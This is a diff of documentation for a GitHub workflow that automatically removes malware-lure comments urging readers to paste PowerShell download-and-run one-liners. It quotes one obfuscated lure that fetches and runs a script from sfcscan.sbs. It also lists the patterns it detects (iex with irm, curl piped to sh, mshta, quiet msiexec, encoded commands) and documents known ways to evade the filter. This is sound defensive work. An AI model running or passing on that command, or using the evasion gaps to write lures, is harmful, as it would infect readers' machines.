@@ -1,25 +1,29 @@
 # Removing comments that ask readers to run a downloaded script
 
-Malware campaigns post a fake "fix" under bug reports: open PowerShell and
-paste a one-liner that downloads a script and runs it. Issue #899 received
+Malware campaigns post a fake "fix" under bug reports: a one-liner for
+PowerShell that downloads a script and runs it. Issue #899 received
 `iex (irm ("s{0}scan.{1}bs" -f "fc","s"))`, which fetches and runs a script
 from `sfcscan.sbs`. `moderation.yml` removes such text automatically;
 `moderation.js` holds the rules and `moderation.test.js` their cases.
 
-## What is removed
+## What is covered
 
 | Text | Action |
 | --- | --- |
 | Issue comment or pull request conversation comment | Deleted |
 | Issue body (`opened`, `edited`) | Replaced with a short English and Hebrew notice, closed as not planned and locked as spam. The title is replaced too if it holds the command. |
 
+Not covered, so such text there needs manual removal:
+
+- pull request descriptions (`pull_request` events are not handled);
+- review comments on pull request diffs: their events run with a read-only
+  token for fork pull requests, which is where such comments come from;
+- GitHub Discussions and commit comments.
+
 The workflow token cannot delete an issue, and nothing blocks the author: that
 needs an organization-level permission which has not been granted. The step
 sets `removed`, `author_id` and `author_login` outputs, and the workflow marks
 where a blocking step would go.
-
-Review comments on pull request diffs are not handled: their events run with a
-read-only token for fork pull requests, which is where such comments come from.
 
 ## Who is moderated
 
@@ -34,32 +38,70 @@ its own `edited` event; runs for one item are serialized.
 
 ## Detection
 
-A text is a candidate when, after undoing PowerShell string tricks (backtick
-escapes, `'a'+'b'`, `"{1}{0}" -f`, `-join`, `[char]` codes, HTML entities,
-typographic dashes and quotes, invisible characters), it contains:
+First the text is read as a reader would copy it: compatibility characters
+folded, HTML entities decoded, invisible characters dropped, typographic
+dashes and quotes made ASCII, and PowerShell string tricks undone (backtick
+and cmd caret escapes, `'a'+'b'`, `"{1}{0}" -f`, `-join`, `[char]` and
+`[char[]]` codes, characters taken from `$ShellId`, `$env:comspec`, `$pshome`
+or `$VerbosePreference`). Indirect calls are resolved: `& (gcm i*x)`,
+`.('iex')`, a variable or alias that holds `iex`, `[scriptblock]::Create(` and
+`$ExecutionContext.InvokeCommand.InvokeScript(` all count as `iex`.
 
-- **download-execute**: something that runs text as code (`iex`,
-  `Invoke-Expression`, `[scriptblock]::Create`, `& (gcm i*x)`, `& ('…')`)
-  within 300 characters of something that downloads (`irm`, `iwr`, `curl`,
-  `wget`, `Invoke-RestMethod`, `Invoke-WebRequest`, `Net.WebClient`,
-  `DownloadString`/`DownloadFile`, `HttpClient`, `Start-BitsTransfer`,
-  `bitsadmin /transfer`, `certutil -urlcache`), in either order;
-- **remote-hta**: `mshta` with a URL;
+A download only counts when its result is run within one statement:
+
+- **download-execute**: a download piped into execution (`irm … | iex`,
+  `… | % { iex $_ }`, `… | powershell -`, `curl … | sh`); a download that is
+  the argument of `iex` (`iex (irm …)`,
+  `iex ((New-Object Net.WebClient).DownloadString(…))`,
+  `[scriptblock]::Create((irm …))`); `powershell -c (irm …)`; or `$v = irm …`
+  followed within 2000 characters by `iex $v`. Downloads are `irm`, `iwr`,
+  `curl`, `wget`, `Invoke-RestMethod`, `Invoke-WebRequest`,
+  `DownloadString`/`DownloadData`/`OpenRead`, `GetStringAsync` and
+  `[Net.WebRequest]::Create`. A web client, `iex`, `& $file` or a download
+  merely appearing in the same text is not enough.
+- **remote-hta**: `mshta` with a URL or a host;
+- **remote-msi**: quiet `msiexec` (`/q`, `/quiet`, `/passive`) installing a
+  package from a URL, on one line;
 - **encoded-command**: `-EncodedCommand` (or a prefix such as `-enc`, `-e`)
-  with base64 UTF-16 text that itself downloads or names a URL. Gesher's own
-  diagnostics start PowerShell with an encoded local command, which can appear
-  in logs, so an encoded command alone is not enough.
+  with at least 24 characters of base64 UTF-16 text that itself contains one
+  of the above, a download or a URL. Gesher's own diagnostics start PowerShell
+  with an encoded local command, which can appear in logs, so an encoded
+  command alone is not enough.
 
-A candidate is kept when the author's own words warn about it (for example
-"do not run", "malware", "scam", "not a fix", "אזהרה", "זדוני", "אל תריצו",
-"אין להריץ") and do not also tell readers to run something ("Open PowerShell",
-"Press Win+R", "Paste the following command", "Fix:", "פתחו את PowerShell",
-"הריצו את הפקודה"). The author's words exclude fenced code, inline code,
-blockquotes and HTML comments, and double-quoted text is not read as an
-instruction, so a warning that quotes the command, or quotes the lure, stays.
-Hidden text cannot make a text a warning, and a denial ("not malware", "לא
-וירוס") is not one. A quote reply that repeats the command without a warning is
-removed.
+Then the author's own words decide. They exclude fenced and inline code,
+blockquotes (quoted from someone else), HTML comments, HTML tags and their
+attributes, `<sub>`/`<sup>`/`<small>` print, links and images (text and
+target), bare URLs, host names and @mentions; text in double quotes is not
+read as an instruction.
+
+1. **Kept as a warning** when the author's words warn about it and do not
+   also tell readers to run something. Strong warnings are enough: "do not
+   run", "not a fix", "malware", "scam", "reported this account", "the comment
+   above", "please delete", "זדוני", "אין להריץ", "התגובה שלמעלה", "נא למחוק".
+   Weaker words that lures also use ("warning:", "beware", "fake",
+   "suspicious", "risky", "avoid", "זהירות", "אזהרה") are enough only when the
+   text says more than the command. A strong warning also counts inside a
+   blockquote, so a reply quoting a warning stays. A denial ("not malware",
+   "לא וירוס") is not a warning.
+2. **Removed** when the author's words tell readers to run something: open a
+   shell, press Win+R, paste or run the following command, a "Fix:" heading,
+   or a line presenting the command as the fix (for example
+   "The official fix from the devs:", "Here's what fixed it:",
+   "הפתרון הרשמי:", "פתחו את PowerShell").
+3. **Removed** when the text is essentially just the command: at most five
+   plain words of the author's own outside the command and code.
+4. For a **comment** only: **removed** when the command reaches any host that
+   is not a well-known installer (`KNOWN_INSTALLER_HOSTS`: Scoop, Chocolatey,
+   rustup, uv, Bun, Deno, pnpm, Docker, .NET and a few more; never hosts where
+   anyone can publish, such as GitHub), or when no host can be read from it.
+5. Otherwise the text is kept and the run logs a notice, so a maintainer can
+   judge it: for example a bug report that mentions installing adb with
+   Scoop's documented one-liner, or an issue body that mentions a command
+   without asking anyone to run it.
+
+So the same Scoop one-liner stays in a contributor's description of what they
+did, but a comment or issue that tells readers to run it is removed (a
+maintainer can repost it).
 
 The workflow runs the job only for text containing one of `PREFILTER_TOKENS`,
 and `classify()` applies the same check; a test keeps the two lists equal.
@@ -67,16 +109,34 @@ Nothing from the text is executed or fetched, at most 65536 characters are
 read, and the log records the author, the item and the text's SHA-256, never
 the text.
 
-## Limits
+## Known misses
 
-A string matcher can be evaded by someone who tries: a command name built at
-run time, a download saved to a file and started separately, or a lure that
-names no command. A warning word in the author's own words together with an
-instruction that is only inside a blockquote is also kept. Such text needs
-manual removal. A removed comment cannot be
-restored from the log; GitHub's notification email of the comment still holds
-it. A replaced issue body stays in the issue's edit history, where a
-maintainer can restore it after a mistake or delete the revision.
+A string matcher can be evaded by someone who tries. Known gaps:
+
+- a download saved to a file and started separately (`iwr … -OutFile a.ps1`
+  then `.\a.ps1`), and commands built at run time in ways not listed above;
+- a lure that names no command, or links to a page with the command;
+- a lure whose instructions are only inside a blockquote while the author's
+  own words carry a warning word; a lure that writes its instruction in
+  double quotes; and a lure that uses a strong warning phrase ("the comment
+  above") without telling readers to run anything;
+- keywords disguised in raw text so that no `PREFILTER_TOKENS` entry appears
+  (for example full-width letters or a zero-width character inside every
+  keyword): the workflow then never starts, although the script itself would
+  detect them;
+- a download whose host is spelled out elsewhere (`irm $u` with `$u` set on
+  another line) counts as an unknown host, which removes a comment but not an
+  issue body.
+
+It can also remove too much: a genuine warning with a sentence that starts
+by telling readers to run something else ("Open PowerShell and run a full
+Defender scan") is removed, as is a contributor telling someone to run a real
+installer's one-liner.
+
+A removed comment cannot be restored from the log; GitHub's notification email
+of the comment still holds it. A replaced issue body stays in the issue's edit
+history, where a maintainer can restore it after a mistake or delete the
+revision.
 
 Validation:
 
